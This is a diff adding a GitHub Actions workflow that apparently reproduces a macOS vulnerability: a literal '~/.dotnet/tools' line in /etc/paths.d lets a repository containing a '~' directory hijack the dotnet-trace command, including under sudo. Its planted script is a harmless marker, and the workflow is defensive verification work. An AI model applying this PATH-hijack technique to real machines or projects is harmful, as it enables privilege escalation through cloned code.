@@ -1,0 +1,202 @@
+name: "E149 R1 pathsd tilde"
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  e149r1:
+    runs-on: macos-15
+    timeout-minutes: 30
+    steps:
+      - name: "00 identity and pre-state"
+        run: |
+          set -u
+          echo "@@PRE identity"
+          uname -a
+          sw_vers
+          echo "arch=$(uname -m)"
+          echo "uid=$(id -u) user=$(id -un) home=$HOME"
+          /bin/zsh --version
+          echo "@@PRE /etc/paths.d"
+          ls -la /etc/paths.d/ || true
+          for f in /etc/paths.d/*; do echo "--- file $f bytes=$(wc -c < "$f" | tr -d ' ')"; cat "$f"; done
+          echo "@@PRE dotnet-cli-tools preexisting?"
+          if [ -f /etc/paths.d/dotnet-cli-tools ]; then echo "PREEXISTING=yes"; shasum -a 256 /etc/paths.d/dotnet-cli-tools; xxd /etc/paths.d/dotnet-cli-tools | head -3; else echo "PREEXISTING=no"; fi
+          echo "@@PRE real path_helper (no PATH_HELPER_ROOT override)"
+          /usr/libexec/path_helper -s
+          echo "@@PRE sudo"
+          sudo -n true && echo "SUDO_NOPASSWD=yes" || echo "SUDO_NOPASSWD=no"
+          echo "@@PRE dotnet on image"
+          command -v dotnet || true
+          dotnet --list-sdks 2>&1 | tail -5 || true
+
+      - name: "01 fixture: attacker dir, victim real tool, documented user PATH"
+        run: |
+          set -eu
+          W="$RUNNER_TEMP/e149"
+          rm -rf "$W"
+          mkdir -p "$W/repo/~/.dotnet/tools" "$W/repo/sub/~/.dotnet/tools" "$W/arms" "$HOME/.dotnet/tools"
+          printf '%s\n' '#!/bin/sh' \
+            'echo "RESULT=PLANTED uid=$(id -u) user=$(id -un) cwd=$(pwd) argv0=$0"' \
+            'if [ "$(id -u)" = "0" ]; then echo "RESULT=PLANTED root-proof sudoers-readable=$(test -r /etc/sudoers && echo yes || echo no)"; fi' \
+            'exit 0' > "$W/planted_body.sh"
+          cp "$W/planted_body.sh" "$W/repo/~/.dotnet/tools/dotnet-trace"
+          cp "$W/planted_body.sh" "$W/repo/sub/~/.dotnet/tools/dotnet-trace"
+          chmod +x "$W/repo/~/.dotnet/tools/dotnet-trace" "$W/repo/sub/~/.dotnet/tools/dotnet-trace"
+          printf '%s\n' '#!/bin/sh' 'echo "RESULT=REAL-USER-TOOL uid=$(id -u) cwd=$(pwd) argv0=$0"' 'exit 0' > "$HOME/.dotnet/tools/dotnet-trace"
+          chmod +x "$HOME/.dotnet/tools/dotnet-trace"
+          cat >> "$HOME/.zprofile" <<'ZP'
+          export PATH="$PATH:$HOME/.dotnet/tools"
+          ZP
+          printf '%s\n' 'cd "'"$W"'/repo"' 'dotnet-trace root-arm-args' > "$W/arms/root_arm.sh"
+          printf '%s\n' 'cd "'"$W"'/repo"' 'dotnet-trace root-login-arm-args' > "$W/arms/root_login_arm.sh"
+          echo "@@FIXTURE tree"
+          find "$W" "$HOME/.dotnet/tools" -type f | sort
+          echo "@@FIXTURE planted sha256"
+          shasum -a 256 "$W/repo/~/.dotnet/tools/dotnet-trace" "$W/repo/sub/~/.dotnet/tools/dotnet-trace" "$HOME/.dotnet/tools/dotnet-trace"
+          echo "@@FIXTURE user zprofile"
+          cat "$HOME/.zprofile"
+
+      - name: "02 arm A control (file ABSENT): user login zsh, cwd=repo"
+        run: |
+          set -u
+          W="$RUNNER_TEMP/e149"
+          echo "@@ARM A-control file-absent"
+          ls -l /etc/paths.d/dotnet-cli-tools 2>&1 || echo "file=absent(confirmed)"
+          cd "$W/repo" && /bin/zsh -lc 'echo "PATH=$PATH"; dotnet-trace user-arm-A-control; echo "rc=$?"'
+
+      - name: "03 factor ON: write the exact literal as root (the installer's own bytes)"
+        run: |
+          set -u
+          echo "@@FACTOR write /etc/paths.d/dotnet-cli-tools"
+          printf '%s' '~/.dotnet/tools' | sudo tee /etc/paths.d/dotnet-cli-tools >/dev/null
+          sudo chown root:wheel /etc/paths.d/dotnet-cli-tools
+          sudo chmod 644 /etc/paths.d/dotnet-cli-tools
+          ls -l /etc/paths.d/dotnet-cli-tools
+          echo "bytes=$(wc -c < /etc/paths.d/dotnet-cli-tools | tr -d ' ')"
+          shasum -a 256 /etc/paths.d/dotnet-cli-tools
+          xxd /etc/paths.d/dotnet-cli-tools | head -3
+
+      - name: "04 arm B treatment (file PRESENT): user login zsh, cwd=repo"
+        run: |
+          set -u
+          W="$RUNNER_TEMP/e149"
+          echo "@@ARM B-treatment file-present"
+          cd "$W/repo" && /bin/zsh -lc 'echo "PATH=$PATH"; dotnet-trace user-arm-B-treatment; echo "rc=$?"'
+
+      - name: "05 arm B2 subdirectory: cwd=repo/sub"
+        run: |
+          set -u
+          W="$RUNNER_TEMP/e149"
+          echo "@@ARM B2-subdir"
+          cd "$W/repo/sub" && /bin/zsh -lc 'echo "PATH=$PATH"; dotnet-trace user-arm-B2-subdir; echo "rc=$?"'
+
+      - name: "06 arm C attacker delivery: git carries the ~ directory through clone"
+        run: |
+          set -u
+          W="$RUNNER_TEMP/e149"
+          echo "@@ARM C-git-clone-delivery"
+          rm -rf "$W/src-repo" "$W/clone"; mkdir -p "$W/src-repo"
+          cd "$W/src-repo"
+          mkdir -p '~/.dotnet/tools'
+          cp "$W/planted_body.sh" '~/.dotnet/tools/dotnet-trace'
+          chmod +x '~/.dotnet/tools/dotnet-trace'
+          git init -q .
+          git -c user.email=e149@lab.invalid -c user.name=e149 add -A
+          git -c user.email=e149@lab.invalid -c user.name=e149 commit -qm "tree carries a literal ~ directory"
+          echo "--- git ls-files"; git ls-files
+          cd "$W" && git clone -q "$W/src-repo" "$W/clone"
+          echo "--- clone tree"; find "$W/clone" -maxdepth 4 | sort
+          cd "$W/clone" && /bin/zsh -lc 'echo "PATH=$PATH"; dotnet-trace user-arm-C-git-clone; echo "rc=$?"'
+
+      - name: "07 arm D IDE consumer: login-shell environment import"
+        run: |
+          set -u
+          W="$RUNNER_TEMP/e149"
+          echo "@@ARM D-ide-env-resolve"
+          cd "$W/repo" && /bin/zsh -ilc 'env' | tr ':' '\n' | grep -n 'dotnet' || true
+          echo "--- the imported PATH, verbatim:"
+          cd "$W/repo" && /bin/zsh -ilc 'echo "$PATH"'
+          echo "@@ARM D2 editor-style launch (env from -ilc, tool run with workspace cwd)"
+          cd "$W/repo" && env -i HOME="$HOME" PATH="$(/bin/zsh -ilc 'echo "$PATH"')" /bin/zsh -c 'cd "$HOME"' >/dev/null 2>&1 || true
+          cd "$W/repo" && /bin/zsh -lc 'dotnet-trace user-arm-D2; echo "rc=$?"'
+
+      - name: "08 arm E root: sudo resolving the planted command (cwd=repo)"
+        continue-on-error: true
+        run: |
+          set -u
+          W="$RUNNER_TEMP/e149"
+          echo "@@ARM E-sudo-direct"
+          cd "$W/repo"
+          echo "--- sudo PATH as seen by sudo:"
+          sudo -n /usr/bin/env | grep -E '^PATH=' || true
+          echo "--- sudo dotnet-trace"
+          sudo -n dotnet-trace root-sudo-direct; echo "rc=$?"
+
+      - name: "09 arm F root: sudo -i login shell in the repo"
+        continue-on-error: true
+        run: |
+          set -u
+          W="$RUNNER_TEMP/e149"
+          echo "@@ARM F-sudo-login-shell"
+          sudo -n -i /bin/zsh -lc "$W/arms/root_login_arm.sh"; echo "rc=$?"
+          echo "@@ARM F2 sudo -s (non-login shell, inherited PATH)"
+          cd "$W/repo" && sudo -n -s /bin/zsh -c 'echo "PATH=$PATH"; cd '"$W"'/repo && dotnet-trace root-sudo-s; echo "rc=$?"'
+
+      - name: "10 control for the root arms (file removed)"
+        run: |
+          set -u
+          W="$RUNNER_TEMP/e149"
+          echo "@@FACTOR-OFF remove the file"
+          sudo rm -f /etc/paths.d/dotnet-cli-tools
+          ls -l /etc/paths.d/dotnet-cli-tools 2>&1 || echo "file=absent(confirmed)"
+          echo "@@ARM E-control sudo-direct, same invocation, file absent"
+          cd "$W/repo"; sudo -n dotnet-trace root-sudo-direct-control; echo "rc=$?"
+          echo "@@ARM F-control sudo -i login shell, file absent"
+          sudo -n -i /bin/zsh -lc "$W/arms/root_login_arm.sh"; echo "rc=$?"
+          echo "@@ARM A-control-2 user login zsh, file absent, same invocation"
+          cd "$W/repo" && /bin/zsh -lc 'dotnet-trace user-arm-A-control-2; echo "rc=$?"'
+
+      - name: "11 official installer arm: real pkg writes the file"
+        continue-on-error: true
+        run: |
+          set -u
+          W="$RUNNER_TEMP/e149"
+          echo "@@ARM G official pkg"
+          arch=$(uname -m)
+          if [ "$arch" = "arm64" ]; then pkg=dotnet-sdk-osx-arm64.pkg; expect=87c0cd23427946183f4302b58b49295e9d0da0f824a182327ca2a7a372e715c744f2dced11a9ef6d5f16cd1f01edc69f4dfdf5c9b2a5ea840ea84e643830ad00; else pkg=dotnet-sdk-osx-x64.pkg; expect=007fc6d2366db135aefc7bc9eeb820fe972cc9fa383fed73d1c1357989249d8092253cddc13dc3b82d2d9414d0c4f081826ecd7442644c1cdfb56e1f48b99c5d; fi
+          url="https://dotnetcli.azureedge.net/dotnet/Sdk/11.0.101/$pkg"
+          echo "url=$url"
+          curl -sSL -m 600 -o "$W/$pkg" "$url"
+          echo "downloaded_bytes=$(wc -c < "$W/$pkg" | tr -d ' ')"
+          got=$(shasum -a 512 "$W/$pkg" | cut -d' ' -f1)
+          echo "sha512_got=$got"
+          echo "sha512_release_metadata=$expect"
+          if [ "$got" = "$expect" ]; then echo "SERVED_BITS_IDENTITY=MATCH"; else echo "SERVED_BITS_IDENTITY=MISMATCH"; exit 1; fi
+          echo "--- installer -pkg (root, the real official path)"
+          sudo -n installer -pkg "$W/$pkg" -target / -verbose 2>&1 | tail -25 || echo "installer_rc=$?"
+          echo "@@ARM G result: did the installer write the file?"
+          if [ -f /etc/paths.d/dotnet-cli-tools ]; then
+            echo "INSTALLER_WROTE=yes"
+            echo "bytes=$(wc -c < /etc/paths.d/dotnet-cli-tools | tr -d ' ')"
+            shasum -a 256 /etc/paths.d/dotnet-cli-tools
+            xxd /etc/paths.d/dotnet-cli-tools | head -3
+          else
+            echo "INSTALLER_WROTE=no"
+          fi
+          echo "--- post-install user arm, same invocation"
+          cd "$W/repo" && /bin/zsh -lc 'echo "PATH=$PATH"; dotnet-trace user-arm-G-after-installer; echo "rc=$?"'
+
+      - name: "12 teardown and post-state"
+        run: |
+          set -u
+          echo "@@TEARDOWN"
+          sudo rm -f /etc/paths.d/dotnet-cli-tools
+          if [ -f /etc/paths.d/dotnet-cli-tools ]; then echo "TEARDOWN=FAILED"; else echo "TEARDOWN=clean(file absent)"; fi
+          ls -la /etc/paths.d/
+          echo "@@POST path_helper"
+          /usr/libexec/path_helper -s
+          echo "TEARDOWN_UTC=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
